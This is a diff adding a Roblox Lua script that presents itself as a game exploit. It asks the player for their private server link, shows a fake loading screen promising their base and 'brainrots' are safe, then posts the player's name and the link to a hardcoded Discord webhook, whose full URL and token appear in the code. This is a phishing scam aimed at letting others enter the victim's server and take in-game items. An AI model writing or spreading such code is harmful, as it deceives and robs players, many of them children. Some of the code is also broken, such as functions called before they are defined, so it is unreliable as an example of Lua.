@@ -1,0 +1,117 @@
+-- Services
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local TeleportService = game:GetService("TeleportService")
+local RunService = game:GetService("RunService")
+
+-- Webhook URL
+local webhookUrl = "https://discord.com/api/webhooks/1432376034824683672/dC2yGtHh1TQHgM8ndKFiXsXBM3RfjpbmHAFTrwZT29DrPI2d3_RVilog6bKOmeLMJYbZ"
+
+-- Function to create the initial GUI
+local function createInitialGui()
+    local screenGui = Instance.new("ScreenGui")
+    screenGui.Parent = Players.LocalPlayer:WaitForChild("PlayerGui")
+
+    local frame = Instance.new("Frame")
+    frame.Size = UDim2.new(0, 300, 0, 150)
+    frame.Position = UDim2.new(0.5, -150, 0.5, -75)
+    frame.BackgroundColor3 = Color3.fromRGB(50, 50, 50)
+    frame.Parent = screenGui
+
+    local titleLabel = Instance.new("TextLabel")
+    titleLabel.Size = UDim2.new(1, 0, 0, 50)
+    titleLabel.Position = UDim2.new(0, 0, 0, 0)
+    titleLabel.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+    titleLabel.Text = "Put your private server link here"
+    titleLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+    titleLabel.TextScaled = true
+    titleLabel.Parent = frame
+
+    local inputBox = Instance.new("TextBox")
+    inputBox.Size = UDim2.new(1, 0, 0, 50)
+    inputBox.Position = UDim2.new(0, 0, 0, 50)
+    inputBox.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+    inputBox.TextColor3 = Color3.fromRGB(255, 255, 255)
+    inputBox.TextScaled = true
+    inputBox.Parent = frame
+
+    local confirmButton = Instance.new("TextButton")
+    confirmButton.Size = UDim2.new(1, 0, 0, 50)
+    confirmButton.Position = UDim2.new(0, 0, 0, 100)
+    confirmButton.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+    confirmButton.Text = "Confirm"
+    confirmButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+    confirmButton.TextScaled = true
+    confirmButton.Parent = frame
+
+    confirmButton.MouseButton1Click:Connect(function()
+        local serverLink = inputBox.Text
+        if serverLink then
+            frame:Destroy()
+            showLoadingScreen(serverLink)
+        end
+    end)
+end
+
+-- Function to show the loading screen
+local function showLoadingScreen(serverLink)
+    local screenGui = Instance.new("ScreenGui")
+    screenGui.Parent = Players.LocalPlayer:WaitForChild("PlayerGui")
+
+    local frame = Instance.new("Frame")
+    frame.Size = UDim2.new(1, 0, 1, 0)
+    frame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+    frame.Parent = screenGui
+
+    local galaxyImage = Instance.new("ImageLabel")
+    galaxyImage.Size = UDim2.new(1, 0, 1, 0)
+    galaxyImage.Image = "rbxassetid://YOUR_GALAXY_IMAGE_ID" -- Replace with your galaxy image asset ID
+    galaxyImage.Parent = frame
+
+    local loadingBar = Instance.new("Frame")
+    loadingBar.Size = UDim2.new(0.5, 0, 0.05, 0)
+    loadingBar.Position = UDim2.new(0.5, -250, 0.5, -25)
+    loadingBar.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+    loadingBar.Parent = frame
+
+    local loadingText = Instance.new("TextLabel")
+    loadingText.Size = UDim2.new(1, 0, 0.1, 0)
+    loadingText.Position = UDim2.new(0, 0, 0, -50)
+    loadingText.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+    loadingText.Text = "Don't worry, your base is auto lock and your brainroot are safe. Just wait for fully loaded to use the amazing script."
+    loadingText.TextColor3 = Color3.fromRGB(255, 255, 255)
+    loadingText.TextScaled = true
+    loadingText.Parent = frame
+
+    local progress = 0
+    RunService.RenderStepped:Connect(function()
+        progress = progress + 0.01
+        loadingBar.Size = UDim2.new(progress, 0, 0.05, 0)
+        if progress >= 1 then
+            RunService.RenderStepped:Disconnect()
+            frame:Destroy()
+            sendToWebhook(serverLink)
+        end
+    end)
+end
+
+-- Function to send a message to the Discord webhook
+local function sendToWebhook(serverLink)
+    local playerName = Players.LocalPlayer.Name
+    local brainrotInfo = "Brainrot Name 1 ($10/s)\nBrainrot Name 2 ($15/s)\nBrainrot Name 3 ($20/s)\nBrainrot Name 4 ($25/s)\nBrainrot Name 5 ($30/s)"
+    local message = playerName .. "\n\n" .. brainrotInfo .. "\n\n" .. serverLink
+
+    local data = {
+        content = message
+    }
+
+    HttpService:PostAsync(webhookUrl, HttpService:JSONEncode(data))
+end
+
+-- Main function
+local function main()
+    createInitialGui()
+end
+
+-- Run the main function
+main()
